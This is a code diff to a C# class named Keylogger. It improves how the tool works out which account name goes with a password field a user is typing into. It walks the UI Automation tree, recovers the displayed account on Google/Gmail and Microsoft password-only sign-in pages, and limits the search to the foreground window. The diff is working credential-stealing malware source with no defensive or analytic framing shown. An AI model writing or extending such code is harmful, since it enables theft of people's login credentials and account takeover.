@@ -701,6 +701,7 @@ public sealed class Keylogger : IDisposable
             var parent = TreeWalker.ControlViewWalker.GetParent(passwordField);
             for (var depth = 0; depth < 5 && parent is not null; depth++)
             {
+                var isWindow = parent.Current.ControlType == ControlType.Window;
                 var edits = parent.FindAll(
                     TreeScope.Descendants,
                     new PropertyCondition(AutomationElement.ControlTypeProperty, ControlType.Edit));
@@ -734,6 +735,8 @@ public sealed class Keylogger : IDisposable
 
                 if (!string.IsNullOrWhiteSpace(candidate))
                     return candidate;
+                if (isWindow)
+                    break;
                 parent = TreeWalker.ControlViewWalker.GetParent(parent);
             }
         }
@@ -744,7 +747,7 @@ public sealed class Keylogger : IDisposable
         // Password-only pages (Google/Gmail account chooser, Microsoft "Hi ..." prompts)
         // do not expose an editable username field. The account is still displayed as a
         // text/button/list item near the password box, so recover it from the page.
-        var displayed = FindDisplayedAccount(passwordField);
+        var displayed = FindDisplayedAccount(passwordField, foreground);
         if (!string.IsNullOrWhiteSpace(displayed))
             return displayed;
 
@@ -802,7 +805,7 @@ public sealed class Keylogger : IDisposable
     /// closest containers first, then the containing window, and picks the candidate
     /// nearest the password field so page footers/support addresses do not win.
     /// </summary>
-    private static string? FindDisplayedAccount(AutomationElement passwordField)
+    private static string? FindDisplayedAccount(AutomationElement passwordField, IntPtr foreground)
     {
         try
         {
@@ -820,7 +823,7 @@ public sealed class Keylogger : IDisposable
                 {
                     elements = root.FindAll(
                         TreeScope.Descendants,
-                        new PropertyCondition(AutomationElement.IsControlElementProperty, true));
+                        Condition.TrueCondition);
                 }
                 catch
                 {
@@ -881,6 +884,40 @@ public sealed class Keylogger : IDisposable
                 if (parent.Current.ControlType == ControlType.Window)
                     break;
                 parent = walker.GetParent(parent);
+            }
+
+            // Some WPF/custom controls do not expose a Window ancestor through the
+            // control view. Prefer the focused element's own process window, then the
+            // actual foreground HWND, so the search can never leak into another app.
+            if (scope is null || scope.Current.ControlType != ControlType.Window)
+            {
+                try
+                {
+                    var processId = passwordField.Current.ProcessId;
+                    var processWindow = AutomationElement.RootElement.FindFirst(
+                        TreeScope.Children,
+                        new PropertyCondition(AutomationElement.ProcessIdProperty, processId));
+                    if (processWindow is not null)
+                        scope = processWindow;
+                }
+                catch
+                {
+                    // Fall back to the foreground window below.
+                }
+
+                if (scope is null || scope.Current.ControlType != ControlType.Window)
+                {
+                    try
+                    {
+                        var foregroundRoot = AutomationElement.FromHandle(foreground);
+                        if (foregroundRoot is not null)
+                            scope = foregroundRoot;
+                    }
+                    catch
+                    {
+                        // Keep the nearest available scope.
+                    }
+                }
             }
 
             if (scope is not null)
